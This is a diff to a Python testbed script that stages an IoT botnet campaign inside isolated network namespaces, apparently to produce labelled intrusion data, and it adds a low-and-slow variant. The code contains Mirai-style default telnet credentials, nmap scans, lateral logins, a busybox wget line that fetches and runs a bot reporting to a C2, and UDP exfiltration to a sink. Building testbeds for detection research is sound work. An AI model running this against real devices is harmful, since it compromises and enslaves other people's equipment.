@@ -10,6 +10,10 @@ device through the foothold and starts a bot; labelled lateral) and impact (C2 '
 the testbed's sink address). Timing, tool options and target order are drawn from the run seed.
 
 Every target is checked against the run's own address ranges before use; nothing else is ever contacted.
+TB_QUIET=1 runs the quiet, hands-on variant instead (main_quiet): a few spaced single login attempts instead of
+hydra, passive ARP-table discovery and a slow connect scan (nmap -T1) of a few hosts and ports, one or two
+spaced login attempts per lateral target with default credentials, bots with a 60-120 s heartbeat and no
+scanning, long idle periods between actions, and a low-rate UDP stream to the sink as the impact (exfiltration).
 Usage: campaign.py RUNDIR CAL_WINDOWS SEED   (events -> RUNDIR/events.jsonl, transcript -> RUNDIR/session.log)"""
 import json, os, random, re, sys, time
 import pexpect
@@ -71,9 +75,13 @@ def hydra(sh, ip, svc, tasks):
     return (m.group(1), m.group(2)) if m else None
 
 
+QUIET = os.environ.get('TB_QUIET') == '1'
+
+
 def drop_bot(sh, name):
+    q = ' quiet' if QUIET else ''
     sh.run(f'busybox wget -q -O /tmp/.b_{K}_{name}.py http://{ATT}:8000/b && '
-           f'(nohup python3 /tmp/.b_{K}_{name}.py {ATT} 4444 {name} {PFX} >/dev/null 2>&1 &)', 60)
+           f'(nohup python3 /tmp/.b_{K}_{name}.py {ATT} 4444 {name} {PFX}{q} >/dev/null 2>&1 &)', 60)
 
 
 def lateral_login(sh, src, ip, svc, cred):
@@ -175,4 +183,93 @@ def main():
     json.dump(dict(plan, held=held), open(os.path.join(RUN, 'plan.json'), 'w'))
 
 
-main()
+DEFAULTS = [('root', 'xc3511'), ('root', 'vizxv'), ('admin', 'admin'), ('admin', '1234'), ('user', 'user'), ('root', 'admin')]
+
+
+def try_login_wan(u, pw):
+    """one telnet login attempt from the attacker to the forwarded camera port; True if it gives a shell"""
+    p = pexpect.spawn(f'ip netns exec st{K}_att telnet {cfg["gw_wan"]} 2323', encoding='utf-8', codec_errors='replace', timeout=30)
+    try:
+        p.expect('login: '); p.sendline(u); p.expect('Password: '); p.sendline(pw)
+        return p.expect([PROMPT, 'login: ', 'incorrect', pexpect.TIMEOUT, pexpect.EOF], timeout=20) == 0
+    finally:
+        p.close(force=True)
+
+
+def try_login_lan(sh, ip, cred):
+    """one telnet attempt from the foothold's shell; on success start a quiet bot and come back"""
+    p = sh.p; name = DEV[ip]; u, pw = cred
+    p.sendline(f'telnet {ip}'); p.expect('login: '); p.sendline(u); p.expect('Password: '); p.sendline(pw)
+    i = p.expect(['Login incorrect', PROMPT, pexpect.TIMEOUT], timeout=20)
+    if i == 1 and p.after.startswith(name):
+        sh.run('id', 60); drop_bot(sh, name); p.sendline('exit'); p.expect(PROMPT, timeout=60)
+        return True
+    if i == 0:          # the device closes the connection after one failed login: back at the foothold
+        p.expect(PROMPT, timeout=30)
+        return False
+    p.sendcontrol(']'); p.sendline('quit'); p.expect(PROMPT, timeout=30)
+    return False
+
+
+def main_quiet():
+    t0 = R.randint(16, 40)
+    plan = dict(mode='quiet', t0=t0, entry_fail=R.randint(0, 2), max_held=R.choice([3, 4]), n_scan=R.randint(3, 5),
+                pps=R.choice([10, 20, 40]))
+    json.dump(plan, open(os.path.join(RUN, 'plan.json'), 'w'))
+    held = []; ent = cfg['entry']; good = TEL[ent]
+    wait_window(CAL + t0)
+    # ---- entry: a few spaced single login attempts with guessed credentials, then the right one
+    wrong = [c for c in DEFAULTS if tuple(c) != tuple(good)]
+    for c in R.sample(wrong, plan['entry_fail']):
+        ts = time.time(); ok = try_login_wan(*c); log('entry', 'telnet-try', 'attacker', ent, ok=ok, t0=ts); idle(1, 3)
+    ts = time.time(); sh = Shell(); sh.login(*good); sh.run('id')
+    log('entry', 'telnet-login', 'attacker', ent, ok=True, t0=ts); held.append(ent)
+    idle(4, 10)
+    # ---- recon: passive neighbour table, then a slow connect scan of a few hosts on two ports
+    ts = time.time(); out = sh.run('cat /proc/net/arp')
+    hosts = [h for h in re.findall(r'^(\d+\.\d+\.\d+\.\d+)', out, re.M) if inside(h) and DEV.get(h) not in (None, ent, 'hub')]
+    log('recon', 'arp-read', ent, None, ok=True, t0=ts, hosts=len(hosts))
+    if len(hosts) < plan['n_scan']:     # neighbour table too small: the camera's subnet is known, pick from it
+        hosts = [d['ip'] for d in cfg['devices'] if d['name'] not in (ent, 'hub')]
+    R.shuffle(hosts); hosts = hosts[:plan['n_scan']]
+    idle(1, 3)
+    ts = time.time()
+    out = sh.run(f'nmap -sT -Pn -n -T1 -p 22,23 {" ".join(hosts)} -oG -', 1800)
+    svc = {}
+    for line in out.splitlines():
+        mm = re.match(r'Host: (\S+).*Ports: (.*)', line)
+        if mm:
+            svc[mm.group(1)] = [int(x.split('/')[0]) for x in mm.group(2).split(', ') if '/open/' in x]
+    log('recon', 'nmap-ports', ent, None, ok=True, t0=ts, services={DEV.get(k, k): v for k, v in svc.items()})
+    idle(4, 10)
+    # ---- lateral: one or two spaced default-credential attempts per telnet target
+    targets = [ip for ip, ps in svc.items() if 23 in ps]; R.shuffle(targets)
+    for ip in targets:
+        if len(held) >= plan['max_held']:
+            break
+        creds = R.sample(DEFAULTS, 2)
+        if R.random() < 0.6 and TEL.get(DEV[ip]) and tuple(TEL[DEV[ip]]) in DEFAULTS:   # it knows this vendor's default
+            creds[1] = tuple(TEL[DEV[ip]])
+        for c in creds:
+            ts = time.time()
+            try:
+                ok = try_login_lan(sh, ip, c)
+            except Exception as e:
+                ok = False; sh.p.sendcontrol(']'); sh.p.sendline('quit'); sh.p.expect(PROMPT, timeout=30)
+            log('lateral', 'telnet-login-bot' if ok else 'telnet-try', ent, DEV[ip], ok=ok, t0=ts)
+            if ok:
+                held.append(DEV[ip]); break
+            idle(1, 3)
+        idle(4, 10)
+    ts = time.time(); drop_bot(sh, ent); log('lateral', 'bot-foothold', ent, ent, ok=True, t0=ts)
+    # ---- c2: quiet beacons only
+    ts = time.time(); idle(8, 15); log('c2', 'beacon', None, None, ok=True, t0=ts, bots=list(held))
+    # ---- impact: low-rate UDP stream from the bots to the sink (exfiltration)
+    cmd = open(os.path.join(RUN, 'c2.cmd'), 'a', buffering=1)
+    dur = R.randint(3, 5) * WIN
+    ts = time.time(); cmd.write(f'UDP {cfg["sink"]} {dur:.0f} {plan["pps"]}\n'); time.sleep(dur)
+    cmd.write('STOP\n'); log('impact', 'udp-exfil', None, None, ok=True, t0=ts, bots=list(held))
+    json.dump(dict(plan, held=held), open(os.path.join(RUN, 'plan.json'), 'w'))
+
+
+main_quiet() if QUIET else main()
